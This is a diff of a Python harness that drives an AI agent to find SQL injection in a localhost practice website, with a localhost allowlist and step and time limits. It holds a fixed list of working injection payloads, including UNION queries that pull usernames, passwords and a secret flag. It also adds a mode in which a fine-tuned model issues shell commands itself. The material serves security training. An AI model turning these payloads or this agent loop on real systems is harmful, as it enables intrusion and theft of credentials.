@@ -1,20 +1,19 @@
 """
 agent_loop.py
 -------------
-This is the HARNESS: the program that runs the agent in a loop. It:
-  1. asks the "brain" what to try next,
-  2. sends that to the website,
-  3. reads the response and checks it for signs of SQL injection,
-  4. decides whether to stop (found it / too many tries / out of time),
-  5. writes a short report.
+The HARNESS: runs the agent in a loop. It asks the "brain" what to do, performs
+the action, checks the result for signs of SQL injection, decides when to stop,
+and writes a report.
 
-Right now the "brain" is a simple fixed list (a PLACEHOLDER). Later we will
-replace the `brain_choose_next` function with our fine-tuned AI model, and the
-rest of this file will keep working unchanged.
+Two brains (set BRAIN in config.py):
+  - "script": a fixed list of demo payloads sent to the search box. No AI needed,
+    always works. Good for a quick, reliable demo.
+  - "model": the fine-tuned AI model decides each step itself and issues real
+    shell commands, which the safe executor runs. Needs the model to be served
+    (see config.MODEL_API_URL).
 
-How to run it (the practice website must be running first):
-    ./.venv/Scripts/python.exe targets/vuln_app/app.py      (in one terminal)
-    ./.venv/Scripts/python.exe agent/agent_loop.py          (in another)
+Run it (the practice website must be running first):
+    ./.venv/Scripts/python.exe agent/agent_loop.py
 """
 
 import os
@@ -23,39 +22,30 @@ import time
 import datetime
 from urllib.parse import urlparse
 
-# Make sure Python can find our other files (config.py, analyzer.py) in this folder.
 sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
 import config
 import analyzer
+import executor
+import model_brain
 
-import requests  # a simple library for sending web requests
+import requests
 
 
-# ---------------------------------------------------------------------------
-# SAFETY: refuse any target that is not on our localhost allowlist.
-# ---------------------------------------------------------------------------
 def safety_check(url):
     host = urlparse(url).hostname
     if host not in config.ALLOWED_HOSTS:
         raise SystemExit(
-            f"REFUSED: '{host}' is not an allowed target. "
-            f"Allowed: {sorted(config.ALLOWED_HOSTS)}"
+            f"REFUSED: '{host}' is not an allowed target. Allowed: {sorted(config.ALLOWED_HOSTS)}"
         )
 
 
 # ---------------------------------------------------------------------------
-# THE PLACEHOLDER "BRAIN".
-# Each entry is (thought, payload): a short reason, then the text to inject.
-# This mimics the Thought -> Command style our AI will use. LATER, the AI
-# decides these itself; for now we use a fixed plan so we can test the harness.
+# SCRIPT BRAIN (no AI): a fixed plan of (thought, payload) pairs.
 # ---------------------------------------------------------------------------
 PLAN = [
-    ("First do a normal search, to see how the page behaves normally.",
-     "Laptop"),
-    ("Add a single quote to see if it breaks the SQL query (error-based test).",
-     "'"),
-    ("Try an always-true condition to see if I can change the query's logic.",
-     "' OR '1'='1"),
+    ("First do a normal search, to see how the page behaves normally.", "Laptop"),
+    ("Add a single quote to see if it breaks the SQL query.", "'"),
+    ("Try an always-true condition to change the query's logic.", "' OR '1'='1"),
     ("Use a UNION to pull the hidden users table through the search box.",
      "' UNION SELECT id, username, password, role FROM users -- "),
     ("Use a UNION to steal the secret flag from the flags table.",
@@ -63,132 +53,132 @@ PLAN = [
 ]
 
 
-def brain_choose_next(step_number, history):
-    """Decide the next (thought, payload). Returns None when out of ideas.
+def run_script_mode():
+    """Send fixed payloads to the search box over HTTP."""
+    print("Brain: SCRIPT (fixed demo payloads)\n")
+    history, evidence, start, confirmed = [], [], time.time(), False
 
-    *** This function is the placeholder for the AI model. ***
-    """
-    if step_number < len(PLAN):
-        return PLAN[step_number]
-    return None
-
-
-# ---------------------------------------------------------------------------
-# THE ACTION: send the chosen payload to the website and return its response.
-# ---------------------------------------------------------------------------
-def run_action(payload):
-    url = config.TARGET_URL + config.SEARCH_PATH
-    response = requests.get(url, params={config.SEARCH_PARAM: payload}, timeout=10)
-    return response.text
-
-
-# ---------------------------------------------------------------------------
-# THE MAIN LOOP.
-# ---------------------------------------------------------------------------
-def main():
-    safety_check(config.TARGET_URL)
-    print(f"Target: {config.TARGET_URL}  (localhost only)")
-    print(f"Limits: at most {config.MAX_STEPS} steps or {config.TIME_LIMIT_SECONDS}s\n")
-
-    history = []          # everything we tried and what happened
-    evidence = []         # the proof lines for the report
-    start_time = time.time()
-    confirmed = False
-
-    for step in range(config.MAX_STEPS):
-        # Stop condition: out of time.
-        if time.time() - start_time > config.TIME_LIMIT_SECONDS:
+    for step in range(min(config.MAX_STEPS, len(PLAN))):
+        if time.time() - start > config.TIME_LIMIT_SECONDS:
             print("Stopping: time limit reached.")
             break
+        thought, payload = PLAN[step]
+        print(f"--- Step {step + 1} ---\nThought: {thought}\nTrying : {payload!r}")
 
-        # Ask the brain what to try next.
-        choice = brain_choose_next(step, history)
-        if choice is None:
-            print("Stopping: the brain has nothing left to try.")
-            break
-        thought, payload = choice
+        url = config.TARGET_URL + config.SEARCH_PATH
+        observation = requests.get(url, params={config.SEARCH_PARAM: payload}, timeout=10).text
 
-        # Stop condition: avoid repeating the exact same payload.
-        already_tried = [h["payload"] for h in history]
-        if payload in already_tried:
-            print(f"Skipping a repeat payload: {payload!r}")
-            continue
-
-        print(f"--- Step {step + 1} ---")
-        print(f"Thought: {thought}")
-        print(f"Trying : {payload!r}")
-
-        response_text = run_action(payload)
-
-        # Analyze the response for signs of injection.
-        error_sign = analyzer.looks_like_sql_error(response_text)
-        flag = analyzer.contains_flag(response_text)
-        history.append({"payload": payload, "error": error_sign, "flag": flag})
-
-        if error_sign:
-            print(f"  -> Database error leaked ('{error_sign}') = the site is INJECTABLE.")
-            evidence.append(
-                f"- Payload `{payload}` made the database show an error "
-                f"(`{error_sign}`). This confirms SQL injection."
-            )
-            confirmed = True
-        if flag:
-            print(f"  -> Extracted secret data: {flag}")
-            evidence.append(
-                f"- Payload `{payload}` extracted secret data through the search box: `{flag}`."
-            )
-            confirmed = True
-        if not error_sign and not flag:
-            print("  -> no obvious sign of injection.")
+        err = analyzer.looks_like_sql_error(observation)
+        flag = analyzer.contains_flag(observation)
+        history.append({"command": f"search q={payload!r}", "observation": "(web response)",
+                        "error": err, "flag": flag})
+        confirmed = _report_step(err, flag, payload, evidence) or confirmed
         print()
-
-        # Stop condition (success): we stole the secret flag, goal reached.
         if flag:
-            print("Goal reached: injection confirmed AND secret data extracted.\n")
+            print("Goal reached: injection confirmed and secret data extracted.\n")
             break
 
-    write_report(confirmed, evidence, history, start_time)
+    write_report(confirmed, evidence, history, start)
 
 
-def write_report(confirmed, evidence, history, start_time):
-    duration = round(time.time() - start_time, 1)
+def run_model_mode():
+    """Let the fine-tuned model choose real shell commands; the executor runs them."""
+    print("Brain: MODEL (the fine-tuned AI chooses the commands)\n")
+    goal = (
+        f"Find and confirm a SQL injection in the web app at {config.TARGET_URL}. "
+        f"Begin by exploring the site. The product search page is "
+        f"{config.SEARCH_PATH} with a parameter named '{config.SEARCH_PARAM}'."
+    )
+    history, evidence, start, confirmed = [], [], time.time(), False
+
+    for step in range(config.MAX_STEPS):
+        if time.time() - start > config.TIME_LIMIT_SECONDS:
+            print("Stopping: time limit reached.")
+            break
+        try:
+            thought, command = model_brain.choose_next(goal, history)
+        except Exception as e:  # noqa: BLE001
+            print(f"Stopping: could not reach the model at {config.MODEL_API_URL}\n  ({e})")
+            break
+        if not command:
+            print("Stopping: the model did not return a command.")
+            break
+
+        print(f"--- Step {step + 1} ---\nThought: {thought}\nCommand: {command}")
+        if command.strip().lower() == "done":
+            print("The model signalled it is done.\n")
+            break
+
+        observation = executor.run_command(command)
+        short = observation if len(observation) < 300 else observation[:300] + " ..."
+        print(f"Observation: {short}")
+
+        err = analyzer.looks_like_sql_error(observation)
+        flag = analyzer.contains_flag(observation)
+        history.append({"thought": thought, "command": command, "observation": observation,
+                        "error": err, "flag": flag})
+        confirmed = _report_step(err, flag, command, evidence) or confirmed
+        print()
+        if flag:
+            print("Goal reached: injection confirmed and secret data extracted.\n")
+            break
+
+    write_report(confirmed, evidence, history, start)
+
+
+def _report_step(err, flag, what, evidence):
+    """Print and record evidence for one step. Returns True if something confirmed."""
+    confirmed = False
+    if err:
+        print(f"  -> Database error leaked ('{err}') = the site is INJECTABLE.")
+        evidence.append(f"- `{what}` caused a database error (`{err}`). This confirms SQL injection.")
+        confirmed = True
+    if flag:
+        print(f"  -> Extracted secret data: {flag}")
+        evidence.append(f"- `{what}` extracted secret data: `{flag}`.")
+        confirmed = True
+    if not err and not flag:
+        print("  -> no obvious sign of injection.")
+    return confirmed
+
+
+def write_report(confirmed, evidence, history, start):
+    duration = round(time.time() - start, 1)
     now = datetime.date.today().isoformat()
-
-    lines = []
-    lines.append("# SQL Injection Assessment Report")
+    lines = [
+        "# SQL Injection Assessment Report", "",
+        f"- **Target:** {config.TARGET_URL}",
+        f"- **Brain:** {config.BRAIN}",
+        f"- **Date:** {now}",
+        f"- **Steps taken:** {len(history)}",
+        f"- **Time taken:** {duration} seconds",
+        f"- **Result:** {'VULNERABLE to SQL injection' if confirmed else 'No SQL injection confirmed'}",
+        "", "## Evidence",
+    ]
+    lines += evidence if evidence else ["- None found within the step/time limit."]
+    lines += ["", "## Every step the agent took", "",
+              "| # | command / payload | db error? | secret? |", "|---|---|---|---|"]
+    for i, h in enumerate(history, 1):
+        cmd = str(h.get("command", "")).replace("|", "\\|")
+        err = h.get("error") or "-"
+        flag = h.get("flag") or "-"
+        lines.append(f"| {i} | `{cmd}` | {err} | {flag} |")
     lines.append("")
-    lines.append(f"- **Target:** {config.TARGET_URL}{config.SEARCH_PATH} "
-                 f"(parameter `{config.SEARCH_PARAM}`)")
-    lines.append(f"- **Date:** {now}")
-    lines.append(f"- **Steps taken:** {len(history)}")
-    lines.append(f"- **Time taken:** {duration} seconds")
-    verdict = "VULNERABLE to SQL injection" if confirmed else "No SQL injection confirmed"
-    lines.append(f"- **Result:** {verdict}")
-    lines.append("")
-    if evidence:
-        lines.append("## Evidence")
-        lines.extend(evidence)
-    else:
-        lines.append("## Evidence")
-        lines.append("- None found within the step/time limit.")
-    lines.append("")
-    lines.append("## Every step the agent took")
-    lines.append("")
-    lines.append("| # | payload sent | database error? | secret stolen? |")
-    lines.append("|---|---|---|---|")
-    for i, h in enumerate(history, start=1):
-        err = h["error"] if h["error"] else "-"
-        flag = h["flag"] if h["flag"] else "-"
-        payload = h["payload"].replace("|", "\\|")
-        lines.append(f"| {i} | `{payload}` | {err} | {flag} |")
-    lines.append("")
-    lines.append("_Note: the 'brain' that chose these payloads is a placeholder. "
-                 "It will be replaced by the fine-tuned AI model later._")
 
     os.makedirs(os.path.dirname(config.REPORT_PATH), exist_ok=True)
     with open(config.REPORT_PATH, "w", encoding="utf-8") as f:
         f.write("\n".join(lines) + "\n")
     print(f"Report written to: {config.REPORT_PATH}")
+
+
+def main():
+    safety_check(config.TARGET_URL)
+    print(f"Target: {config.TARGET_URL}  (localhost only)")
+    print(f"Limits: at most {config.MAX_STEPS} steps or {config.TIME_LIMIT_SECONDS}s")
+    if config.BRAIN == "model":
+        run_model_mode()
+    else:
+        run_script_mode()
 
 
 if __name__ == "__main__":
